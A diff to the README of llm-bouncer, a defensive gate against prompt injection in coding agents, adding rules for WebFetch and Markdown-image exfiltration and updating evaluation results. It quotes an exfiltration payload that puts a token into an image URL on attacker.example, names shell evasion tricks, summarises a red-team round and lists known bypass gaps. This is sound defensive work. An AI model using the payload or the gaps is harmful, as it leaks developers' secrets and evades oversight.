@@ -4,7 +4,7 @@
 
 AI agents read a lot of text they did not write: web pages, files, command output, MCP tool results. Any of it can contain hidden instructions. `llm-bouncer` keeps a record of *what* the agent read and *where it came from*, and checks every tool call against that record before it runs.
 
-> **Status: v0.8.4.** Labelling, a pre-tool-use gate, an evaluation kit and, new, an **effects gate**: with Claude Code's sandbox on, shell commands run freely and llm-bouncer mediates what they *do* (network, files that run code later) instead of guessing from what they *say*. Every decision comes from fixed rules, not from a model.
+> **Status: v0.8.5.** Labelling, a pre-tool-use gate, an evaluation kit and an **effects gate**: with Claude Code's sandbox on, shell commands run freely and llm-bouncer mediates what they *do* (network, files that run code later) instead of guessing from what they *say*. Every decision comes from fixed rules, not from a model. New in v0.8.5: two quiet ways out are closed. `WebFetch` needs a grant after untrusted content, like any other connection, and Markdown images and links that carry data ask before they are written or sent (see [rule 5](#the-rules)).
 
 ## The effects gate (recommended)
 
@@ -20,7 +20,7 @@ llm-bouncer setup     # prints the sandbox settings to add to ~/.claude/settings
 llm-bouncer doctor    # in your project: is the effects gate on? if not, which setting to fix
 ```
 
-On the eval, harmless tasks stopped for any reason fall from 8 of 19 to 4 of 19 (each fixed with one `grant`), and attacks blocked outright rise from 28% to 67%. Design, numbers and limits: [docs/effects.md](docs/effects.md). Without the sandbox, the command rules below apply as before.
+On the eval, harmless tasks stopped for any reason fall from 9 of 22 to 5 of 22 (each fixed with one `grant`), and attacks blocked outright rise from 29% to 65%. Design, numbers and limits: [docs/effects.md](docs/effects.md). Without the sandbox, the command rules below apply as before.
 
 ## What it does
 
@@ -43,11 +43,14 @@ Each ledger entry (`~/.llm-bouncer/sessions/<session>.jsonl`) records:
 
 ## The rules
 
-1. **Is the call risky?** Bash commands that download and run code, send data out, touch secrets, publish (`git push`, `npm publish`, `gh pr create`) or destroy; writes (through Write/Edit or Bash redirects, `tee`, `cp`, `sed -i`) to `.env`, agent config (`.claude/`, `CLAUDE.md`, `AGENTS.md`, `.mcp.json`), CI config, `.git/hooks/` and `.git/config`, shell rc files, `.ssh/`, `.aws/`; reads of secret files; `WebFetch` with a very long query, query value or path segment; MCP tools whose names act (send, post, create, delete, email, pay and so on), unless the name starts with a read-only verb (get, list, read, search...). Anything else is left alone.
+1. **Is the call risky?** Bash commands that download and run code, send data out, touch secrets, publish (`git push`, `npm publish`, `gh pr create`) or destroy; writes (through Write/Edit or Bash redirects, `tee`, `cp`, `sed -i`) to `.env`, agent config (`.claude/`, `CLAUDE.md`, `AGENTS.md`, `.mcp.json`), CI config, `.git/hooks/` and `.git/config`, shell rc files, `.ssh/`, `.aws/`; reads of secret files; `WebFetch` with a very long query, query value or path segment; images and links in Markdown or HTML the call writes or sends whose URL carries data (rule 5); MCP tools whose names act (send, post, create, delete, email, pay and so on), unless the name starts with a read-only verb (get, list, read, search...). Anything else is left alone.
 2. **Echo check → deny.** If a risky call contains a URL, email or specific command that first appeared in untrusted text this session, it is blocked. URLs and emails must match exactly (ignoring case, invisible characters, http vs https and an added query string), so `github.com` in docs does not match a push to `github.com/you/repo`; every one seen is kept as a short hash, so a page cannot hide the real one behind thousands of decoys. Commands must appear whole, ignoring case and spacing. A command only counts if it names something specific (a host, path, address or payload), so copying a generic `git push` from docs asks instead of blocking. The model is told why, so it can tell the developer.
 3. **Risky after untrusted → ask.** If the agent read web, MCP or other tool output this session and now wants to do something risky, Claude Code asks the developer to approve.
 
 4. **After untrusted content, allowlist only.** Once the session has read web, MCP or other outside content, a Bash command runs without a prompt only if every part of it is on a short read-only/routine allowlist (`ls`, `cat`, `grep`, `find` without `-exec`/`-delete`, `git status`/`diff`/`log`/`add`/`commit`, test runners…). Command substitution, heredocs, redirections, env-var prefixes and `./script` always ask. MCP tools ask unless their name starts with a read-only verb (`get_`, `list_`, `search_`…), and fetch URLs or search queries that look like they carry a secret ask. A red-team showed that a list of "risky" commands alone cannot keep up with what a shell can do (`c''url`, download-then-run, `git config core.hooksPath`, npm `postinstall`). Set `tainted_mode: denylist` to go back to rules 1–3 only.
+5. **Two quiet ways out.** Data can leave without a call that looks like sending:
+   - **`WebFetch`.** Whatever the agent puts in a URL reaches that host. After untrusted content, a fetch needs a grant for its host, as a sandboxed command's connection does: one from `llm-bouncer grant HOST`, or a URL or domain you typed in your prompt (not if the untrusted content came from that host). Following a link exactly as the page or search result wrote it is allowed, because it carries nothing the agent added; changing its path or adding a query string makes it a new URL. Otherwise Claude Code asks, and the reason gives the `grant` command. Set `on_fetch_after_taint` to `deny` or `allow` to change this.
+   - **Markdown and HTML images and links.** `![](https://attacker.example/p.png?d=<your token>)` in a PR description, an issue comment, a chat message or a README leaks the token the moment someone views it: an image loads by itself. A call that writes or sends an image (`![]()`, `[ref]: URL`, `<img src>`) or link (`[]()`, `<a href>`) whose URL holds something that looks like a secret, a query value longer than 40 characters or, for an image, a path segment that long, is risky (`markdown_exfil`): it asks after untrusted content and is denied if the URL's address came from that content. No `mcp:` grant lifts it. What an `Edit` replaces does not count, only what it writes. Change the length with `max_markdown_url_data_chars`.
 
 If labelling a tool result crashes (for example on a maliciously nested MCP result), or its label cannot be saved (a full disk), the session is still marked as having read untrusted content. If the ledger disappears while Claude Code's transcript shows earlier tool calls, the session is treated the same way, permanently.
 
@@ -135,7 +138,7 @@ When a sandboxed command's change to a CI or build file is reverted, or its conn
 
 ## Evaluation
 
-`llm-bouncer eval` replays bundled scenarios through the real hooks: each one is a short session (what the agent read, then one tool call) with the outcome the policy should give. 44 are attacks, including 5 **known gaps** the default policy misses on purpose, and 19 are normal work. The `rt-*` attacks come from a [red-team round](#red-team) against v0.4.1.
+`llm-bouncer eval` replays bundled scenarios through the real hooks: each one is a short session (what the agent read, then one tool call) with the outcome the policy should give. 48 are attacks, including 4 **known gaps** the default policy misses on purpose, and 22 are normal work. The `rt-*` attacks come from a [red-team round](#red-team) against v0.4.1.
 
 ```bash
 llm-bouncer eval                                     # table + summary
@@ -145,12 +148,12 @@ llm-bouncer eval --check                             # exit 1 if results drift (
 llm-bouncer eval --gate both                         # command rules vs the effects gate
 ```
 
-The table below is the command gate. For the effects gate (attacks caught 40 / 44, blocked outright 30 / 44, harmless asked 0 / 19, harmless blocked until granted 4 / 19), see [docs/effects.md](docs/effects.md).
+The table below is the command gate. For the effects gate (attacks caught 45 / 48, blocked outright 31 / 48, harmless asked 1 / 22, harmless blocked until granted 4 / 22), see [docs/effects.md](docs/effects.md).
 
 | Policy | Attacks caught (deny or ask) | Blocked outright | Harmless calls asked | Harmless calls blocked |
 |---|---|---|---|---|
-| default | 39 / 44 (89%) | 13 / 44 (30%) | 7 / 19 (37%) | 1 / 19 (5%) |
-| strict (`file` and `command` also taint) | 41 / 44 (93%) | 14 / 44 (32%) | 9 / 19 (47%) | 1 / 19 (5%) |
+| default | 44 / 48 (92%) | 14 / 48 (29%) | 8 / 22 (36%) | 1 / 22 (4%) |
+| strict (`file` and `command` also taint) | 46 / 48 (96%) | 15 / 48 (31%) | 10 / 22 (46%) | 1 / 22 (4%) |
 
 The one wrongly blocked harmless call is real: the developer asks to install Rust, the agent reads the official rustup page, and runs the exact command it shows. The echo rule cannot tell an official install command from a planted one. Scenario files live in [`src/llm_bouncer/evals/scenarios/`](src/llm_bouncer/evals/scenarios/); add a YAML file with the same shape to test your own.
 
@@ -160,7 +163,7 @@ These numbers measure the **gate**, given what the agent tries to do. They do no
 
 On 24 Nov 2026, 16 attacks were run against v0.4.1 in a sandbox, by sending the installed hooks exactly what Claude Code would send after a poisoned page or a malicious MCP server: 11 got through. Against v0.5.0 the same 16 are all blocked or asked. Those tests assume the model *was* fooled and tried to act; whether a given model falls for the injection is a separate question this tool does not answer.
 
-Known gaps left open on purpose (in the eval as `gap-*`): editing an ordinary source or test file and then running the allowlisted test command still runs that code; leaking data that does not look like a secret (code, file names) in a short WebFetch query; injections planted in repo files or command output with the default `taint_sources`.
+Known gaps left open on purpose (in the eval as `gap-*`): editing an ordinary source or test file and then running the allowlisted test command still runs that code; injections planted in repo files or command output with the default `taint_sources`.
 
 The asked rate on harmless work after reading the web rose to 37% with allowlist mode (installing packages, `curl` GETs). Run `LLM_BOUNCER_MODE=monitor` on your own sessions to measure it before enforcing.
 
@@ -170,6 +173,7 @@ The asked rate on harmless work after reading the web rose to 37% with allowlist
 - Risky-action rules are regexes; in a session that read untrusted content the allowlist backs them up, but the allowlist is only as tight as the commands on it (test runners execute project code).
 - Taint lasts until you run `llm-bouncer review`. Once the agent reads a web page, every later risky action asks.
 - Tamper detection relies on Claude Code's transcript. Deleting the ledger *and* the transcript, or deleting the ledger after exactly one tool call when the hook input has no `tool_use_id`, is not noticed.
+- A short piece of data that does not look like a secret (`?u=alice`) in a Markdown image URL, or in a link the developer granted the host of, is not caught. What the agent says in its own chat reply is not a tool call, so the gate does not see Markdown there.
 - Hints are simple rules, not a classifier. They miss paraphrased attacks and can flag harmless text.
 - Trust is per source type. `file` and `command` output is treated as untrusted because attackers can plant text there.
 - Pasted text inside a prompt is not yet separated from typed text (`user_pasted` is reserved).
